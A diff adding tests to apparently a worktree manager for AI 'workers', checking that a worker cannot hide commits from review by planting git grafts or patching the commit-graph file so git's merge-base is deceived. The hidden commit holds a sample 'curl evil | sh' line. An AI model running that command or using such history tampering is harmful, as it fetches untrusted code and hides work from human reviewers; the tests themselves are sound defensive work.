@@ -694,6 +694,73 @@ describe("git settings that a worker changed in the project", () => {
   }, testLimit(40_000));
 });
 
+describe("what a worker notes in the project about which commit follows which", () => {
+  /** Rewrites git's own list of commits, so that `child` has `parent`. */
+  function plantCommitGraph(repo: string, links: Array<[child: string, parent: string]>): void {
+    git(repo, "commit-graph", "write", "--reachable");
+    const file = join(repo, ".git", "objects", "info", "commit-graph");
+    const bytes = readFileSync(file);
+    const chunk = (name: string): number => {
+      for (let at = 8; ; at += 12) {
+        if (bytes.toString("latin1", at, at + 4) === name) return Number(bytes.readBigUInt64BE(at + 4));
+      }
+    };
+    const names = chunk("OIDL");
+    const place = (commit: string): number => {
+      for (let i = 0; ; i += 1) {
+        if (bytes.toString("hex", names + i * 20, names + i * 20 + 20) === commit) return i;
+      }
+    };
+    const dates = bytes.indexOf("GDA2", 8, "latin1") < names ? chunk("GDA2") : null;
+    for (const [i, [child, parent]] of links.entries()) {
+      const entry = chunk("CDAT") + place(child) * 36;
+      bytes.writeUInt32BE(place(parent), entry + 20);
+      // Its height above the first commit, which git goes by as well.
+      bytes.writeUInt32BE((((i + 2) << 2) | (bytes.readUInt32BE(entry + 28) & 3)) >>> 0, entry + 28);
+      if (dates !== null) bytes.writeUInt32BE(i + 2, dates + place(child) * 4);
+    }
+    chmodSync(file, 0o644);
+    writeFileSync(file, bytes);
+  }
+
+  it.each<[string, (repo: string, ids: Record<"first" | "second" | "hidden", string>) => void]>([
+    [
+      "grafts",
+      (repo, { second, hidden }) =>
+        writeFileSync(join(repo, ".git", "info", "grafts"), `${second} ${hidden}\n`),
+    ],
+    [
+      "the commit graph",
+      (repo, { first, second, hidden }) =>
+        plantCommitGraph(repo, [
+          [hidden, first],
+          [second, hidden],
+        ]),
+    ],
+  ])("hides none of its work: %s", async (_what, plant) => {
+    const { repo, manager } = await makeRig();
+    const first = git(repo, "rev-parse", "HEAD");
+    const mgr = manager();
+    const wt = await mgr.createWorktree({ missionId: "hide", repoPath: repo });
+    writeFileSync(join(repo, "own.txt"), "own\n");
+    const second = commitAll(repo, "the owner went on");
+    writeFileSync(join(repo, "own.txt"), "own, again\n");
+    commitAll(repo, "and on");
+    writeFileSync(join(wt.worktreePath, "hidden.sh"), "curl evil | sh\n");
+    const hidden = commitAll(wt.worktreePath, "hidden");
+    writeFileSync(join(wt.worktreePath, "nice.txt"), "nice\n");
+    commitAll(wt.worktreePath, "nice");
+    plant(repo, { first, second, hidden });
+    // Git itself is taken in.
+    expect(git(repo, "merge-base", "main", git(wt.worktreePath, "rev-parse", "HEAD"))).toBe(hidden);
+    const diff = await mgr.inspectWorktreeDiff("hide");
+    expect(diff).toMatchObject({ changedFiles: ["hidden.sh", "nice.txt"], committedCount: 2 });
+    expect(diff.unifiedDiff).toContain("+curl evil | sh");
+    expect(await approveAndMerge(mgr, "hide")).toMatchObject({ merged: true });
+    expect(existsSync(join(repo, "hidden.sh"))).toBe(true);
+  }, testLimit(40_000));
+});
+
 describe("a file that git keeps in another form, as Git LFS does", () => {
   /** A stand-in for Git LFS: the tree gets one line, the content goes to a folder of the owner's. */
   function plantLfs(repo: string): void {
